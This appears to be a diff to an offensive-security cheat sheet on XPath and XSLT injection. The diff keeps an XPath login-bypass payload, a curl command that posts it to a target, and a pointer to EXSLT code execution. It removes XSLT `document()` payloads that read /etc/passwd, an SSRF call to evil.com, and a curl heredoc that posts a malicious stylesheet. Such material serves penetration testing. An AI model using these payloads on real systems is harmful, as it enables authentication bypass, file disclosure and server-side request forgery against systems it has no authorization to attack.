@@ -33,12 +33,6 @@ user = "admin'] | //user[*='"  → returns all users
 Worse than XPath: XSLT is Turing-complete and many engines support
 file I/O and RCE.
 
-### document() function — file read
-```xml
-<xsl:value-of select="document('file:///etc/passwd')"/>
-<xsl:value-of select="document('http://evil.com/x')"/>  ← SSRF
-```
-
 ### EXSLT — RCE on some engines
 ```xml
 <!-- Saxon -->
@@ -63,15 +57,6 @@ file I/O and RCE.
 # XPath
 curl -X POST "$TARGET/login" -d "user=' or '1'='1&pass=anything"
 
-# XSLT file read
-curl -X POST "$TARGET/transform" --data-binary @- <<'EOF'
-<?xml version="1.0"?>
-<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
-  <xsl:template match="/">
-    <xsl:value-of select="document('file:///etc/passwd')"/>
-  </xsl:template>
-</xsl:stylesheet>
-EOF
 ```
 
 ## Severity
